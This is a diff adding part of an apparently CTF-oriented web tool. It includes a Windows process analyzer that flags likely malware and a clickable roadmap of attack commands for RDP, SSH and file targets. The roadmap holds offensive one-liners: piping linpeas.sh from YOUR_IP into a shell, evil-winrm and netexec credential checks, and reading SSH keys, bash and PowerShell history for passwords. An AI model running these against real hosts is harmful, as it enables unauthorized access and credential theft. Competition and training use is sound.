+    const m=raw.match(/^([A-Za-z][A-Za-z ]*?)\s*:\s?(.*)$/);
+    if(m){const key=m[1].toLowerCase().replace(/ /g,"");
+      if(FIELDS[key]){cur[FIELDS[key]]=m[2].trim();cols.add(FIELDS[key]);last=FIELDS[key];has=true;continue;}}
+    if(last){cur[last]=(cur[last]+" "+raw.trim()).trim();}
+  }
+  push();
+  return recs.length?{recs,cols}:null;
+}
+
+function analyze(recs){
+  const byPid={}; recs.forEach(r=>{if(r.pid)byPid[String(parseInt(r.pid,10))]=r;});
+  const pname=ppid=>{const p=byPid[String(parseInt(ppid,10))];return p?base(p.name):null;};
+  const out=recs.map(r=>{
+    const nm=base(r.name), p=r.path||"", cmd=r.cmd||"";
+    const flags=[]; let launcher=false;
+    // R1: system name not in System32
+    if(SYS.includes(nm) && p && !pathOk(nm,p))
+      flags.push(["r","system name, but path isn't System32"]);
+    // R2: typo in the name (looks like a system name, but isn't one)
+    if(nm.length>=4 && !SYS.includes(nm)){
+      const near=SYS.find(s=>s.length>=4 && lev(nm,s)===1);
+      if(near) flags.push(["r",'looks like "'+near+'" — possible typo']);
+    }
+    // R3: parent anomaly
+    if(EXP_PARENT[nm] && r.ppid){const pn=pname(r.ppid);
+      if(pn && pn!==EXP_PARENT[nm]) flags.push(["r",'parent "'+pn+'", expected "'+EXP_PARENT[nm]+'"']);}
+    // R4: suspicious command line
+    if(cmd){const hits=CMD_BAD.filter(([re])=>re.test(cmd)).map(([,t])=>t);
+      if(hits.length){flags.push(["r","cmd: "+hits.join(", ")]);
+        if(SCRIPT_HOSTS.includes(nm)) launcher=true;}}
+    // R5: suspicious location
+    if(p && SUSP_PATH.test(p)) flags.push(["o","path in Temp/AppData/Users…"]);
+    const score=flags.reduce((s,f)=>s+(f[0]==="r"?3:1),0);
+    return {r,nm,flags,score,launcher,parentName:r.ppid?pname(r.ppid):null};
+  });
+  out.sort((a,b)=>b.score-a.score || a.nm.localeCompare(b.nm));
+  return out;
+}
+
+q("#procBtn").onclick=()=>{
+  const text=q("#procIn").value;
+  const msg=q("#procMsg"); msg.textContent="";
+  if(!text.trim()){msg.innerHTML='<span class="warn">paste the output into the box</span>';return;}
+  const parsed=fromCsv(text)||fromFl(text);
+  const outBox=q("#procOut");
+  if(!parsed){
+    outBox.style.display="block";
+    q("#procSummary").innerHTML='<span class="warn">Can\'t reliably parse this output.</span> '
+      +'Reason: <code>Format-Table</code> wraps long lines unpredictably. Run the command above on the host '
+      +'(<b>ConvertTo-Csv</b>) and paste its output — it\'s unambiguous. '
+      +'(<code>Format-List</code> is also accepted.)';
+    q("#procLead").innerHTML=""; q("#procTable").innerHTML=""; q("#procLnHint").style.display="none";
+    return;
+  }
+  const fmt=fromCsv(text)?"CSV":"Format-List";
+  const rows=analyze(parsed.recs);
+  renderProcs(rows,parsed.cols,fmt);
+};
+
+function renderProcs(rows,cols,fmt){
+  q("#procOut").style.display="block";
+  window._procRows=rows;
+  const have=["pid","ppid","name","path","cmd"].filter(c=>cols.has(c));
+  const nameEn={pid:"PID",ppid:"parent",name:"name",path:"path",cmd:"command line"};
+  const missing=["pid","ppid","name","path","cmd"].filter(c=>!cols.has(c));
+  const skipped=[];
+  if(!cols.has("path")) skipped.push("path (System32/Temp)");
+  if(!cols.has("ppid")) skipped.push("parent anomaly");
+  if(!cols.has("cmd")) skipped.push("command line");
+  const susp=rows.filter(r=>r.score>0);
+  const red=rows.filter(r=>r.flags.some(f=>f[0]==="r")).length;
+  const org=susp.length-red;
+  let s="Parsed <b>"+rows.length+"</b> processes (format: "+fmt+"). Columns: <b>"
+    +have.map(c=>nameEn[c]).join(", ")+"</b>.";
+  if(missing.length) s+=' <span class="warn">Missing: '+missing.map(c=>nameEn[c]).join(", ")
+    +(skipped.length?" → rules not applied: "+skipped.join(", "):"")+"</span>";
+  s+="<br>Suspicious: <b>"+susp.length+"</b> ";
+  s+='(<span class="pill bad">🔴 '+red+'</span> <span class="pill unk">🟠 '+org+'</span>).';
+  q("#procSummary").innerHTML=s;
+
+  // "who launched the malware" — the most valuable part of the task
+  const launchers=rows.filter(r=>r.launcher);
+  q("#procLead").innerHTML=launchers.length?launchers.map(r=>{
+    const pid=r.r.pid?esc(r.r.pid):"?";
+    const par=r.parentName?("<b>"+esc(r.parentName)+"</b> (PID "+esc(r.r.ppid)+")"):"unknown (parent not in output)";
+    return '<div class="lead">🔪 <b>'+esc(r.r.name)+'</b> (PID '+pid+') looks like a malware launcher. '
+      +'It was started by → '+par+'. <span class="muted">Click the row in the table to see the full chain.</span></div>';
+  }).join(""):"";
+
+  // table
+  let t='<table class="procs"><thead><tr><th>Suspicion</th><th>PID</th><th>Parent</th><th>Name</th>'
+    +'<th>Path</th><th>Command line</th><th>Reasons</th></tr></thead><tbody>';
+  for(const r of rows){
+    const sp=r.score>=3?'<span class="pill bad">high</span>':r.score>0?'<span class="pill unk">low</span>':'<span class="muted">—</span>';
+    const pid=r.r.pid?esc(r.r.pid):"—";
+    const par=r.r.ppid?esc(r.r.ppid)+(r.parentName?" "+esc(r.parentName):""):"—";
+    const chips=r.flags.length?'<div class="chips">'+r.flags.map(f=>'<span class="chip '+f[0]+'">'+esc(f[1])+'</span>').join("")+'</div>':'<span class="muted">—</span>';
+    const clk=r.r.pid?' class="clk" onclick="chainHi('+parseInt(r.r.pid,10)+')"':'';
+    t+='<tr id="prow-'+(r.r.pid?parseInt(r.r.pid,10):"x")+'"'+clk+'>'
+      +'<td>'+sp+'</td><td><code>'+pid+'</code></td><td>'+par+'</td>'
+      +'<td><b>'+esc(r.r.name||"—")+'</b></td>'
+      +'<td><span class="cmdcell" title="'+esc(r.r.path||"")+'">'+esc(r.r.path||"—")+'</span></td>'
+      +'<td><span class="cmdcell" title="'+esc(r.r.cmd||"")+'">'+esc(r.r.cmd||"—")+'</span></td>'
+      +'<td>'+chips+'</td></tr>';
+  }
+  q("#procTable").innerHTML=t+"</tbody></table>";
+  q("#procLnHint").style.display="none";
+}
+
+function chainHi(pid){
+  document.querySelectorAll("#procTable tr").forEach(tr=>tr.classList.remove("ln-self","ln-parent","ln-child"));
+  const rows=window._procRows||[];
+  const self=rows.find(r=>r.r.pid&&parseInt(r.r.pid,10)===pid); if(!self)return;
+  const sEl=document.getElementById("prow-"+pid); if(sEl)sEl.classList.add("ln-self");
+  // parent
+  let pName=null;
+  if(self.r.ppid){const pp=parseInt(self.r.ppid,10);const pEl=document.getElementById("prow-"+pp);
+    if(pEl){pEl.classList.add("ln-parent");const pr=rows.find(r=>r.r.pid&&parseInt(r.r.pid,10)===pp);pName=pr?pr.r.name:null;}}
+  // children
+  let kids=0;
+  rows.forEach(r=>{if(r.r.ppid&&parseInt(r.r.ppid,10)===pid){const el=document.getElementById("prow-"+parseInt(r.r.pid,10));if(el){el.classList.add("ln-child");kids++;}}});
+  const h=q("#procLnHint");h.style.display="block";
+  h.innerHTML='Chain for <b class="s">'+esc(self.r.name)+'</b> (PID '+pid+'): '
+    +'<b class="p">green</b> — who started it'+(pName?" ("+esc(pName)+")":" (not in output)")
+    +', <b class="c">yellow</b> — what it started ('+kids+').';
+}
+
+// ---- Cheats ----
+const CHEATS=["INDEX.md","CHEATSHEET.md","jeopardy/00-overview.md","jeopardy/01-web.md",
+  "jeopardy/02-crypto.md","jeopardy/03-forensics-stego.md","jeopardy/04-reversing-pwn.md",
+  "jeopardy/05-osint.md","jeopardy/06-encoding-misc.md","jeopardy/07-windows-rdp.md"];
+const nice=n=>n.replace("jeopardy/","").replace(".md","");
+q("#cheatLinks").innerHTML=CHEATS.map(c=>'<a data-f="'+c+'" onclick="loadCheat(\''+c+'\')">'+nice(c)+"</a>").join("");
+async function loadCheat(name){
+  document.querySelectorAll(".cheatlinks a").forEach(a=>a.classList.toggle("on",a.dataset.f===name));
+  q("#cheatBody").innerHTML="<p class='muted'>…</p>";
+  try{
+    const r=await(await api("/api/cheats?file="+encodeURIComponent(name))).json();
+    q("#cheatBody").innerHTML=r.error?("<p class='warn'>"+r.error+"</p>"):mdToHtml(r.text);
+  }catch(e){q("#cheatBody").innerHTML="<p class='warn'>error: "+e+"</p>";}
+}
+
+// ======================================================================
+// Start roadmap — three entry points (graph engine ported from koth_map).
+// Nodes = navigator: 1-3 signpost commands + jump to a tool/reference (SSOT).
+// ======================================================================
+const RN={
+ rdp:{tier:0,cat:'rdp',kick:'Start',title:'🪟 RDP / Windows',tag:'start',sub:'Windows target given',
+  desc:'Target is a Windows machine over RDP, you have or are hunting for creds. First check what\'s open and whether it lets you in, then choose: a shell (faster, native copy-paste) or the RDP GUI.',
+  groups:[{h:'Quick look',items:[
+    {c:'ctf web → Connect tab',n:'enter IP/user/pass — port scan + WinRM/SSH/RDP check'},
+    {c:'ports: 5985=WinRM · 22=SSH · 3389=RDP',n:'WinRM/SSH = shell and native copy-paste; RDP = GUI, single session'}]}],
+  go:{tab:'connect'},next:['rdp_check']},
+ files:{tier:0,cat:'files',kick:'Start',title:'📁 Have files',tag:'start',sub:'artifact(s) given',
+  desc:'Image, pcap, binary, log, archive, ciphertext… First figure out what it really is, then drop it into the auto-solver.',
+  groups:[{h:'First reflex',items:[
+    {c:'file ARTIFACT',n:'file type (extension lies)'},
+    {c:'strings -n 6 ARTIFACT | grep -iE "flag|ctf|\\{"',n:'quick flag in strings'}]}],
+  next:['files_id']},
+ ssh:{tier:0,cat:'ssh',kick:'Start',title:'🔑 SSH / Linux',tag:'start',sub:'Linux target given',
+  desc:'Target is a Linux machine over SSH. Check the port and creds, log into a shell, look around and hunt for the flag and a way up.',
+  groups:[{h:'Quick look',items:[
+    {c:'ctf web → Connect tab',n:'check 22 and whether creds work'},
+    {c:'ssh user@HOST',n:'or the "open shell" button in Connect'}]}],
+  go:{tab:'connect'},next:['ssh_login']},
+
+ rdp_check:{tier:1,cat:'rdp',kick:'RDP · step 1',title:'Ports + creds',tag:'1',sub:'what\'s open, does it let you in',
+  desc:'Check which services are alive and whether the creds work. WinRM(5985) or SSH(22) → the "shell works" branch. Only RDP(3389) → the "no shell" branch (GUI).',
+  groups:[{h:'Check',items:[
+    {c:'netexec winrm HOST -u user -p pass',n:'does WinRM let you in?'},
+    {c:'netexec smb HOST -u user -p pass --shares',n:'SMB + what\'s visible'},
+    {c:'the Connect tab gives a verdict and a ready command',n:'prefer WinRM > SSH > RDP'}]}],
+  go:{tab:'connect'},next:['rdp_shell_ok','rdp_shell_fail']},
+ files_id:{tier:1,cat:'files',kick:'Files · step 1',title:'Identify type',tag:'1',sub:'file · binwalk · exif',
+  desc:'What is it really? Look at the magic bytes, embedded files and metadata.',
+  groups:[{h:'Identify',items:[
+    {c:'file ARTIFACT ; xxd ARTIFACT | head',n:'magic bytes'},
+    {c:'binwalk ARTIFACT',n:'embedded files?'},
+    {c:'exiftool ARTIFACT',n:'metadata / comments'}]}],
+  next:['files_solve']},
+ ssh_login:{tier:1,cat:'ssh',kick:'SSH · step 1',title:'Login',tag:'1',sub:'password or key',
+  desc:'Log in by password or key. Creds are often the same as in configs/DB (password reuse).',
+  groups:[{h:'Login',items:[
+    {c:'ssh user@HOST',n:'password'},
+    {c:'chmod 600 id_rsa ; ssh -i id_rsa user@HOST',n:'by key'},
+    {c:'ssh -o StrictHostKeyChecking=no user@HOST',n:'skip the fingerprint prompt'}]}],
+  go:{tab:'connect'},next:['ssh_enum']},
+
+ rdp_shell_ok:{tier:2,cat:'ok',kick:'RDP · success',title:'✅ Shell works',tag:'WinRM/SSH',sub:'work in a terminal',
+  desc:'You have a WinRM/SSH shell → no GUI needed. It\'s a normal terminal on Arch, so copy-paste works natively both ways — the clipboard problem disappears. Now hunt for data and processes with commands.',
+  groups:[{h:'Your shell',items:[
+    {c:'evil-winrm -i HOST -u user -p pass',n:'inside: upload file ; download file'},
+    {c:'native copy-paste',n:'that\'s why a shell beats RDP for "find and submit the flag"'}]}],
+  next:['rdp_data','rdp_proc']},
+ rdp_shell_fail:{tier:2,cat:'fail',kick:'RDP · failed',title:'⛔ No shell',tag:'RDP only',sub:'fix copy-paste',
+  desc:'Only the RDP GUI is left (single session). The main pain is copying text TO the host and back. Do these in order to get the clipboard working both ways; if not — use side channels to move files.',
+  groups:[
+   {h:'1 · Enable clipboard in the client',items:[
+    {c:'xfreerdp3 /v:HOST /u:user /p:pass /cert:ignore +clipboard',n:'+clipboard = shared clipboard'},
+    {c:'Remmina → connection settings → "Share clipboard"',n:'if using Remmina'}]},
+   {h:'2 · Restart rdpclip on the host (most common cause)',items:[
+    {c:'taskkill /im rdpclip.exe /f',n:'in the host session (cmd/PowerShell)'},
+    {c:'rdpclip.exe',n:'run it again → copy-paste revives both ways, no reconnect'}]},
+   {h:'3 · If the clipboard is still dead — workaround',items:[
+    {c:'xfreerdp3 ... /drive:share,/tmp/share',n:'shared drive on the host: move files both ways'},
+    {c:'local: impacket-smbserver pub /tmp/share -smb2support',n:'on host: copy \\\\YOUR_IP\\pub\\file C:\\Temp\\'},
+    {c:'local: python3 -m http.server 80',n:'on host: iwr http://YOUR_IP/file -OutFile C:\\Temp\\file'}]}],
+  go:{cheat:'jeopardy/07-windows-rdp.md'},next:['rdp_data']},
+ files_solve:{tier:2,cat:'files',kick:'Files · step 2',title:'Auto-solver',tag:'ctf',sub:'drop into Solvers',
+  desc:'Drop the file into the Solvers tab — scripts/ctf picks the solver by type and shows the command.',
+  groups:[{h:'Run',items:[
+    {c:'Solvers tab → drag a file',n:'png→stego · pcap→exfil · ELF/PE→binprof · .log→logtriage'},
+    {c:'ctf ARTIFACT',n:'same from terminal; solve.py unrolls recursively'}]}],
+  go:{tab:'solvers'},next:['files_cat']},
+ ssh_enum:{tier:2,cat:'ssh',kick:'SSH · step 2',title:'Recon',tag:'2',sub:'id · sudo -l · SUID',
+  desc:'You\'re in. Quick enum: who you are, what you can do, where the weak spots for escalation are.',
+  groups:[{h:'Enum',items:[
+    {c:'id ; sudo -l ; uname -a',n:'who, what\'s allowed as root, which kernel'},
+    {c:'find / -perm -4000 -type f 2>/dev/null',n:'SUID binaries'},
+    {c:'curl http://YOUR_IP/linpeas.sh | sh',n:'host linpeas locally (target has no internet)'}]}],
+  next:['ssh_loot']},
+
+ rdp_data:{tier:3,cat:'rdp',kick:'RDP · loot',title:'Hunt for data',tag:'loot',sub:'files · strings · registry',
+  desc:'Hunt for the flag/data with commands — in the shell or in PowerShell inside RDP. Full set — in handbook 07.',
+  groups:[{h:'PowerShell',items:[
+    {c:'Get-ChildItem C:\\Users -Recurse -EA SilentlyContinue | ? {$_.Name -match "flag|pass|secret"}',n:'by name'},
+    {c:'Get-ChildItem C:\\Users -Recurse -File -EA SilentlyContinue | Select-String "flag\\{|password" -List',n:'by content (grep)'},
+    {c:'Get-Content (Get-PSReadlineOption).HistorySavePath',n:'PowerShell history — often passwords'}]}],
+  go:{cheat:'jeopardy/07-windows-rdp.md'},next:['rdp_proc']},
+ rdp_proc:{tier:3,cat:'rdp',kick:'RDP · processes',title:'"Evil" process',tag:'procs',sub:'find and name it',
+  desc:'The "find the malicious process" task. Collect processes to CSV and paste into the Processes tab — it flags the suspicious ones and shows who launched what.',
+  groups:[{h:'Collect + analyze',items:[
+    {c:'Get-CimInstance Win32_Process | Select ProcessId,ParentProcessId,Name,ExecutablePath,CommandLine | ConvertTo-Csv -NoTypeInformation',n:'on the host'},
+    {c:'Processes tab → paste output',n:'flags by rules, shows the parent→child chain'}]}],
+  go:{tab:'procs'},next:[]},
+ files_cat:{tier:3,cat:'files',kick:'Files · reference',title:'By category',tag:'reference',sub:'stego/crypto/rev…',
+  desc:'Open the handbook for the artifact type — full set of tricks and commands there.',
+  groups:[{h:'Where',items:[
+    {c:'image/audio → 03-forensics-stego',n:''},
+    {c:'cipher/encoding → 02-crypto · 06-encoding',n:''},
+    {c:'binary/pwn → 04-reversing-pwn',n:''}]}],
+  go:{cheat:'INDEX.md'},next:[]},
+ ssh_loot:{tier:3,cat:'ssh',kick:'SSH · loot',title:'Find the flag',tag:'loot',sub:'grep · home dirs · configs',
+  desc:'Hunt for the flag and creds to reuse/escalate.',
+  groups:[{h:'Search',items:[
+    {c:'grep -riE "flag\\{|password|secret" / 2>/dev/null',n:'everywhere (slow — narrow the path)'},
+    {c:'cat /home/*/.bash_history ~/.ssh/id_rsa 2>/dev/null',n:'history and keys'},
+    {c:'ls -la /home/* ; sudo -l',n:'home dirs and privileges'}]}],
+  next:[]},
+};
+const REDGES=[
+ ['rdp','rdp_check'],['files','files_id'],['ssh','ssh_login'],
+ ['rdp_check','rdp_shell_ok'],['rdp_check','rdp_shell_fail'],
+ ['files_id','files_solve'],['ssh_login','ssh_enum'],
+ ['rdp_shell_ok','rdp_data'],['rdp_shell_ok','rdp_proc'],['rdp_shell_fail','rdp_data'],
+ ['files_solve','files_cat'],['ssh_enum','ssh_loot'],
+];
+const RTL={0:'Where do you start — pick one',2:'RDP: shell worked or not?',3:'Final — find the flag/data'};
+const RC={rdp:'rm-c-rdp',files:'rm-c-files',ssh:'rm-c-ssh',ok:'rm-c-ok',fail:'rm-c-fail'};
+const RACC={rdp:'--rm-rdp',files:'--rm-files',ssh:'--rm-ssh',ok:'--rm-ok',fail:'--rm-fail'};
+
+(function(){
+  const tiersEl=q('#rmTiers'), svg=q('#rmWires');
+  const buckets={};
+  Object.entries(RN).forEach(([id,n])=>{(buckets[n.tier]=buckets[n.tier]||[]).push(id);});
+  Object.keys(buckets).sort((a,b)=>a-b).forEach(t=>{
+    const td=document.createElement('div');td.className='rm-tier';
+    if(RTL[t]){const l=document.createElement('div');l.className='rm-tlabel';l.textContent=RTL[t];td.appendChild(l);}
+    buckets[t].forEach(id=>{const n=RN[id];
+      const b=document.createElement('button');b.className='rm-node '+RC[n.cat];b.dataset.id=id;b.type='button';
+      const tag=document.createElement('span');tag.className='rm-tag';tag.textContent=n.tag;
+      const nt=document.createElement('span');nt.className='rm-nt';nt.textContent=n.title;
+      const ns=document.createElement('span');ns.className='rm-ns';ns.textContent=n.sub;
+      b.append(tag,nt,ns);b.addEventListener('click',()=>rmSelect(id));td.appendChild(b);});
+    tiersEl.appendChild(td);
+  });
+  const kick=q('#rmKick'),title=q('#rmTitle'),desc=q('#rmDesc'),body=q('#rmBody'),head=q('#rmHead');
+  let current=null;
+  function tabName(t){return{connect:'Connect',solvers:'Solvers',procs:'Processes',cheats:'Cheatsheets'}[t]||t;}
+  function cheatName(c){return (c||'').replace('jeopardy/','').replace('.md','');}
+  function goTab(name){const b=document.querySelector('nav button[data-tab="'+name+'"]');if(b)b.click();}
+  function rmGo(go){if(!go)return;if(go.tab)goTab(go.tab);else if(go.cheat){goTab('cheats');loadCheat(go.cheat);}}
+  function cssVar(v){return getComputedStyle(document.documentElement).getPropertyValue(v).trim()||'#888';}
+  window.rmSelect=function(id){
+    const n=RN[id];current=id;
+    document.querySelectorAll('.rm-node').forEach(x=>x.classList.toggle('active',x.dataset.id===id));
+    head.style.setProperty('--nc','var('+RACC[n.cat]+')');
+    kick.textContent=n.kick;title.textContent=n.title;desc.textContent=n.desc;
+    body.innerHTML='';body.style.setProperty('--nc','var('+RACC[n.cat]+')');
+    if(n.go){const a=document.createElement('div');a.className='rm-actions';
+      const btn=document.createElement('button');btn.className='rm-act';btn.type='button';
+      btn.textContent=n.go.tab?('→ Open "'+tabName(n.go.tab)+'"'):('→ Reference: '+cheatName(n.go.cheat));
+      btn.addEventListener('click',()=>rmGo(n.go));a.appendChild(btn);body.appendChild(a);}
+    n.groups.forEach(g=>{const gd=document.createElement('div');gd.className='rm-grp';
+      const h=document.createElement('h4');const dot=document.createElement('span');dot.className='rm-dot';
+      h.appendChild(dot);h.appendChild(document.createTextNode(g.h));gd.appendChild(h);
+      g.items.forEach(it=>{const c=document.createElement('div');c.className='rm-cmd';
+        const pre=document.createElement('pre');pre.textContent=it.c;c.appendChild(pre);
+        const cp=document.createElement('button');cp.className='rm-cp';cp.type='button';cp.textContent='⧉';
+        cp.addEventListener('click',()=>{if(navigator.clipboard)navigator.clipboard.writeText(it.c);cp.textContent='✓';setTimeout(()=>cp.textContent='⧉',1000);});
+        c.appendChild(cp);
+        if(it.n){const nn=document.createElement('span');nn.className='rm-note';nn.textContent=it.n;c.appendChild(nn);}
+        gd.appendChild(c);});
+      body.appendChild(gd);});
+    if(n.next&&n.next.length){const nx=document.createElement('div');nx.className='rm-nexts';
+      const lb=document.createElement('div');lb.className='rm-lbl';lb.textContent='next steps';nx.appendChild(lb);
+      n.next.forEach(nid=>{const g=document.createElement('button');g.className='rm-goto';g.type='button';
+        g.textContent=RN[nid].title;g.addEventListener('click',()=>rmSelect(nid));nx.appendChild(g);});
+      body.appendChild(nx);}
+    body.scrollTop=0;window.rmDraw();
+  };
+  window.rmDraw=function(){
+    const host=svg.parentElement,hb=host.getBoundingClientRect();
+    if(!hb.width)return;
+    svg.setAttribute('viewBox','0 0 '+hb.width+' '+hb.height);
+    while(svg.firstChild)svg.removeChild(svg.firstChild);
+    if(window.matchMedia('(max-width:760px)').matches)return;
+    const center=(el,edge)=>{const r=el.getBoundingClientRect();
+      return{x:r.left-hb.left+r.width/2,y:edge==='b'?r.bottom-hb.top:r.top-hb.top};};
+    REDGES.forEach(([a,b])=>{const ea=tiersEl.querySelector('.rm-node[data-id="'+a+'"]'),eb=tiersEl.querySelector('.rm-node[data-id="'+b+'"]');
+      if(!ea||!eb)return;const p1=center(ea,'b'),p2=center(eb,'t');const act=(current===a||current===b);
+      const path=document.createElementNS('http://www.w3.org/2000/svg','path');const my=(p1.y+p2.y)/2;
+      path.setAttribute('d','M'+p1.x+','+p1.y+' C'+p1.x+','+my+' '+p2.x+','+my+' '+p2.x+','+p2.y);
+      path.setAttribute('fill','none');
+      path.setAttribute('stroke',act?cssVar(RACC[RN[current].cat]):cssVar('--line'));
+      path.setAttribute('stroke-width',act?'2.2':'1.3');path.setAttribute('opacity',act?'.95':'.5');
+      svg.appendChild(path);});
+  };
+  let rt;window.addEventListener('resize',()=>{clearTimeout(rt);rt=setTimeout(window.rmDraw,120);});
+  window.addEventListener('load',window.rmDraw);
+  rmSelect('rdp');setTimeout(window.rmDraw,60);
+})();
+</script>
+</body>
+</html>
